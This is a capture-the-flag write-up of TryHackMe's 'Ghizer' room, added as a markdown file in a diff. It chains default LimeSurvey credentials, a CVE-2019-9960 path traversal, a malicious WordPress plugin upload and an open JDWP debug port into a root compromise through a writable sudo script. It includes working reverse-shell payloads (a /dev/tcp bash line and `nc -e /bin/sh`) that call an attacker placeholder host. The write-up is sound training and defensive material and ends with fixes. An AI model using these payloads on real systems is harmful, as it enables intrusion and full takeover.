@@ -1,0 +1,194 @@
+---
+title: 'Ghizer'
+description: "A walkthrough of TryHackMe's Ghizer — default LimeSurvey admin creds plus a zip-download path traversal leak WordPress credentials, a malicious plugin upload gets a shell, an unauthenticated JVM debug port escalates to a second user, and a replaceable sudo script finishes the box as root."
+date: 2026-07-17
+platform: tryhackme
+room: 'Ghizer'
+roomUrl: 'https://tryhackme.com/room/ghizerctf'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'wordpress'
+  - 'cve'
+  - 'file-upload'
+  - 'lfi'
+  - 'sudo'
+  - 'privesc'
+vulnClasses:
+  - 'weak credentials'
+  - 'arbitrary file read'
+  - 'unrestricted file upload'
+  - 'exposed debug interface'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+## **Ghizer — A Survey Export That Downloads Any File, a JVM Debug Port, and a Sudo Script You Can Swap Out**
+
+_A walkthrough of TryHackMe's "Ghizer" room. A LimeSurvey instance still using its default admin password lets an attacker trigger a zip-export path traversal and read the application's own config file, leaking WordPress credentials. A malicious plugin upload turns that login into a shell, and an unauthenticated Java debug port on the loopback interface becomes a second foothold. The final privilege escalation comes from a_ _`sudo`_ _rule that trusts a file path without protecting what's actually in it._
+
+> Ghizer is an authorized training room on TryHackMe; every step below was performed against a legal practice target. Flags and leaked secret values are redacted. Values shown as `<redacted>` are real on the box but withheld here.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+LimeSurvey 3.15.9 on port 80 is still running its **default admin password** → that login plus **CVE-2019-9960** (an unauthenticated-feeling zip-export path traversal in `downloadZip`) reads arbitrary files as the web server, including the app's own `application/config/config.php` → the config leaks credentials for a WordPress site on port 443 → logging in there and **uploading a malicious "plugin" zip** containing a PHP reverse shell gets code execution as `www-data` → enumerating open ports turns up a **Java debug (JDWP) port bound to the loopback interface with no authentication**; attaching `jdb` and invoking `Runtime.exec()` through it spawns a shell as `veronica` (flag 1) → `veronica`'s only `sudo` rule runs a **fixed script path** as root, but the script's directory lets her delete and recreate that file — swap it for a one-liner that spawns a shell and `sudo` runs it with root (flag 2/root).
+
+Four very different weaknesses — a default password, a path traversal, an open debug port, and a sudo rule that checks a path instead of its contents — chained end to end.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+21/tcp    open  ftp        vsftpd 3.0.3
+80/tcp    open  http       Apache 2.4.18  -> LimeSurvey
+443/tcp   open  ssl/http   Apache 2.4.18  -> WordPress 5.4.2
+18002/tcp open  java-rmi   Java RMI
+39973/tcp open  java-rmi   Java RMI
+```
+
+Anonymous FTP allows login but refuses every listing and download with "Permission denied" — a dead end worth noting and moving past. The two web services on 80 and 443 are the real surface, and the Java RMI ports hint there's a JVM worth watching once there's a shell.
+
+### **The vulnerability: a trusted admin password unlocks a path traversal**
+
+<Callout type="insight">
+
+LimeSurvey 3.15.9 is vulnerable to **CVE-2019-9960**: the survey "download archive" (`.lss` export) feature builds a path from a `sZip` request parameter and never validates it, so `../` segments walk straight out of the intended survey directory. That endpoint is reachable with LimeSurvey's own admin session — and this install still has the **default admin credentials**, so there's no real barrier between an anonymous visitor and arbitrary file read as the web server.
+
+</Callout>
+
+### **Step 1 — LimeSurvey: default admin creds + CVE-2019-9960 arbitrary file read**
+
+Gobuster against port 80 confirms LimeSurvey and its admin panel. The default `admin:password` login still works, which is enough to drive the traversal. Burp makes it easy: export any survey to `.lss`, intercept the "Download archive" request, and edit the `sZip` parameter:
+
+```text
+GET /index.php/admin/export/sa/downloadZip/?sZip=../application/config/config.php
+```
+
+A quick sanity check with `/etc/passwd` first confirms genuine file read (not a cached response), then the real target — the app's own config — comes back with its database section intact:
+
+```text
+Anny:<redacted>
+```
+
+`metasploit`'s `auxiliary/scanner/http/limesurvey_zip_traversals` module automates the same traversal and confirms it against `/etc/passwd` using the same default credentials, with a configurable `DEPTH` for how many `../` segments to climb.
+
+### **Step 2 — WordPress login → malicious plugin upload → shell as** **`www-data`**
+
+The leaked credentials log straight into the WordPress admin panel on port 443. From there, the classic path to code execution is a plugin upload: WordPress plugins are just zipped PHP, and the admin panel will happily install one.
+
+```php
+<?php
+/**
+* Plugin Name: Sa Wordpress Reverse Shell
+* Author: Sa
+*/
+exec("/bin/bash -c 'bash -i >& /dev/tcp/$ATTACKER_IP/4444 0>&1'");
+?>
+```
+
+```text
+zip revshell.zip revshell.php
+# upload revshell.zip through Plugins -> Add New -> Upload Plugin, then activate it
+```
+
+Activating the plugin executes the PHP immediately:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+www-data@ubuntu:/var/www/html/wordpress/wp-admin$
+```
+
+### **Step 3 — an unauthenticated JVM debug port becomes a shell as** **`veronica`**
+
+`netstat -tulp` from the `www-data` shell turns up a port that wasn't in the original nmap scan — `18001`, bound only to the loopback interface. That's the signature of a **JDWP (Java Debug Wire Protocol) port**: Java's remote debugging protocol, which ships with **no authentication by default**. Anyone who can reach it can attach a debugger and run arbitrary code inside the JVM.
+
+<Callout type="insight">
+
+JDWP was designed for a trusted development machine, not a network service. Attaching with `jdb` lets you set a breakpoint on any loaded class, and once execution pauses there, evaluate arbitrary expressions — including `new java.lang.Runtime().exec(...)`. There's no login, no token: reachability is the only control.
+
+</Callout>
+
+```text
+jdb -attach 127.0.0.1:18001
+> classes
+...
+> stop in org.apache.logging.log4j.core.util.WatchManager$WatchRunnable.run()
+Breakpoint hit: ...
+> print new java.lang.Runtime().exec("nc $ATTACKER_IP 1337 -e /bin/sh")
+```
+
+```text
+nc -lvnp 1337
+id
+uid=1000(veronica) gid=1000(veronica) groups=...,sudo,...
+cat user.txt
+THM{<redacted>}
+```
+
+### **Step 4 — a sudo rule that checks a path, not its contents**
+
+```text
+veronica@ubuntu:~$ sudo -l
+(root : root) NOPASSWD: /usr/bin/python3.5 /home/veronica/base.py
+```
+
+`base.py` itself is root-owned and read-only for `veronica` — but nothing stops her from deleting it and writing a new file at the same path:
+
+```text
+rm -rf /home/veronica/base.py
+echo "import pty;pty.spawn('/bin/bash')" > /home/veronica/base.py
+sudo /usr/bin/python3.5 /home/veronica/base.py
+```
+
+```text
+root@ubuntu:~# cat root.txt
+THM{<redacted>}
+```
+
+`sudo` only ever checked that the path matched — never that the file at that path was still the one the administrator intended.
+
+Default LimeSurvey password → CVE-2019-9960 file read → leaked WordPress creds → plugin-upload shell → unauthenticated JDWP → `sudo` on a replaceable script → root.
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) for the first stage alone, and the chain ends in full root:
+
+- **A default admin password** was the only thing standing between an anonymous visitor and a known file-read CVE.
+- **Arbitrary file read as the web server** leaked credentials for a second application entirely.
+- **An unauthenticated debug protocol reachable from a web shell** gave arbitrary code execution inside a second user's process with no exploit needed — just a debugger.
+- **A** **`sudo`** **rule anchored to a path** instead of a verified binary let a low-privilege user substitute their own code for root to run.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Change default credentials on every admin panel**, and patch LimeSurvey past 3.15.9+190214 to close CVE-2019-9960; validate and canonicalize any path built from request parameters before using it in `downloadZip` or equivalent.
+2. **Restrict plugin/theme uploads to trusted administrators only**, and treat an admin panel upload feature as code execution — because it is.
+3. **Never expose a JDWP/debug port, even on the loopback interface, outside a development machine.** If remote debugging is required, bind it to a loopback-only interface _and_ require authentication, or tunnel it over an already-authenticated channel.
+4. **Anchor** **`sudo`** **rules to binaries the target user cannot modify or replace**, including their parent directory's permissions — not just the literal path string.
+
+</Callout>
+
+### **Takeaways**
+
+- **A default password turns every downstream CVE into a free win.** Credential hygiene is the first fix, not the last.
+- **File-read bugs are credential-finders.** The first file worth reading is always the application's own configuration.
+- **A debug protocol with no authentication is a remote shell waiting to happen** — "it's only on the loopback interface" doesn't help once an attacker already has a foothold that _is_ that loopback interface.
+- **`sudo -l`** **output describes a path, not a guarantee.** If the user running the command can also write the file at that path, the rule grants them root outright.
+
+Thanks for reading. Ghizer strings together an old default password, a known CVE, an exposed debug protocol, and a sloppy `sudo` rule into a complete anonymous-to-root chain across two different web applications.
